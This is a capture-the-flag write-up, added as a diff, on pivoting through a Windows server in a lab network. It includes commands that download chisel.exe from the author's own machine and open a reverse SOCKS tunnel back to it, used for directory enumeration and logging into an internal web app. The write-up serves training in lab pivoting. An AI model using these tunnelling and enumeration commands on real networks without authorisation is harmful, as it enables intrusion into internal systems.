@@ -1,0 +1,149 @@
+#+TITLE: PivotSmarter
+#+AUTHOR:
+#+DATE: 2026-12-08
+#+OPTIONS: toc:2 num:t ^:nil
+#+STARTUP: showall
+
+* TL;DR
+An easy Hack Smarter Labs network box about one thing: pivoting. I'm given
+WinRM creds for a Windows server and creds for a web server, but my attacker
+box can't reach the web server's port 80 directly. The Windows server sees the
+internal network, so I use it as a pivot — a chisel reverse SOCKS tunnel — and
+drive my tools through it to enumerate and finally log into the web app. The
+interesting part isn't any exploit (there is none); it's tuning ordinary tools
+to behave over a high-latency SOCKS tunnel.
+
+* The chain
+#+begin_example
+Attacker (Kali) ──VPN──> Windows server (pivot) ──internal──> Web server
+                         $pivot                                $web (:80 unreachable)
+#+end_example
+
+#+begin_src sh
+export pivot=<windows_server_ip>    # ws.lab,  WinRM-reachable
+export web=<web_server_ip>          # web.lab, :80 only on the internal net
+export lhost=<my_vpn_ip>            # used by chisel
+#+end_src
+
+Credentials given:
+- Windows server: =j.smith:<snip>=
+- Web server:     =t.ramsbey:<snip>=
+
+* 1. Access to the Windows server (pivot)
+The Windows server exposes WinRM (5985):
+
+#+begin_src sh
+evil-winrm -i $pivot -u j.smith -p '<snip>'
+#+end_src
+
+#+begin_src powershell
+whoami ; hostname ; ipconfig
+#+end_src
+
+=ipconfig= confirms the pivot has visibility of the internal =10.1.253.0/24=
+network where the web server lives, while Kali does not — which is exactly why
+a pivot is needed.
+
+* 2. Pivoting with chisel (reverse SOCKS)
+The goal is a SOCKS5 tunnel that makes Kali's traffic exit *from* the pivot's
+internal interface.
+
+** 2.1 chisel server (on Kali)
+#+begin_src sh
+./chisel server -p 80 --reverse
+#+end_src
+
+=--reverse= is mandatory — without it the server refuses reverse tunnels. Port
+80 is arbitrary but must match the client.
+
+** 2.2 Transfer chisel.exe to the pivot
+#+begin_src powershell
+upload chisel.exe
+# or: iwr http://$lhost:8000/chisel.exe -OutFile chisel.exe
+#+end_src
+
+I work from =C:\Windows\Temp= because it's writable (some folders returned
+=PermissionDenied=).
+
+** 2.3 chisel client (on the pivot)
+#+begin_src powershell
+cd C:\Windows\Temp
+./chisel.exe client <lhost>:80 R:socks
+#+end_src
+
+=R:socks= is a reverse SOCKS5; by default chisel opens the proxy on
+=127.0.0.1:1080= on the *server* side (Kali). Leave the session open — the
+tunnel lasts as long as the client runs.
+
+** 2.4 proxychains (on Kali)
+#+begin_src conf
+# /etc/proxychains4.conf
+proxy_dns
+[ProxyList]
+socks5  127.0.0.1 1080
+#+end_src
+
+=proxy_dns= is needed if you want to use the internal hostname =web.lab=;
+without it the name resolves on Kali, which can't see the internal net.
+
+* 3. Enumerating the web server through the tunnel
+Confirm the tunnel reaches the target first:
+
+#+begin_src sh
+proxychains -q curl -I http://$web
+#+end_src
+
+** 3.1 gobuster times out
+With defaults (10 threads, 10s timeout) through the tunnel, gobuster times
+out — the SOCKS link can't carry 10 parallel threads. Drop the threads and
+raise the timeout. gobuster's native proxy is more stable than proxychains:
+
+#+begin_src sh
+gobuster dir --proxy socks5://127.0.0.1:1080 \
+  -u http://$web -w /usr/share/wordlists/dirb/common.txt \
+  -x html -t 5 --timeout 30s
+#+end_src
+
+** 3.2 wildcard/redirect noise
+Using the hostname, the server answered *every* URL with a 301 redirect to a
+UUID, making enumeration useless. Exclude the wildcard status (or the constant
+length):
+
+#+begin_src sh
+gobuster dir --proxy socks5://127.0.0.1:1080 \
+  -u http://$web -w /usr/share/wordlists/dirb/common.txt \
+  -x html -t 5 --timeout 30s -b 301,404
+# if the redirect has a constant length, use: --exclude-length <n>
+#+end_src
+
+* 4. Web server access and flag
+To use the app from a browser, point it (or FoxyProxy) at SOCKS5
+=127.0.0.1:1080= and browse to =http://$web/= (or =http://web.lab/= with
+=proxy_dns= on). At the login page, use the web-server creds
+(=t.ramsbey:<snip>=) and retrieve the flag.
+
+* Lessons
+- *Pivoting*: WinRM for initial access + chisel reverse SOCKS to reach a
+  network you can't touch directly. =chisel server -p 80 --reverse= on Kali,
+  =chisel.exe client <lhost> R:socks= on the pivot → SOCKS5 on
+  =127.0.0.1:1080=.
+- *Tune tools for a tunnel*: fewer threads (=-t 5=), higher timeout
+  (=--timeout 30s=); gobuster's native proxy beats proxychains for stability.
+- *Handle wildcards*: =-b= / =--exclude-length= when the server answers
+  everything with the same status/length.
+- =proxy_dns= in proxychains if you want internal hostnames to resolve.
+
+* Appendix — quick commands
+#+begin_src sh
+# Kali
+evil-winrm -i $pivot -u j.smith -p '<snip>'
+./chisel server -p 80 --reverse
+proxychains -q curl -I http://$web
+gobuster dir --proxy socks5://127.0.0.1:1080 -u http://$web \
+  -w /usr/share/wordlists/dirb/common.txt -x html -t 5 --timeout 30s -b 301,404
+#+end_src
+#+begin_src powershell
+# Windows server
+cd C:\Windows\Temp
+./chisel.exe client <lhost>:80 R:socks
+#+end_src
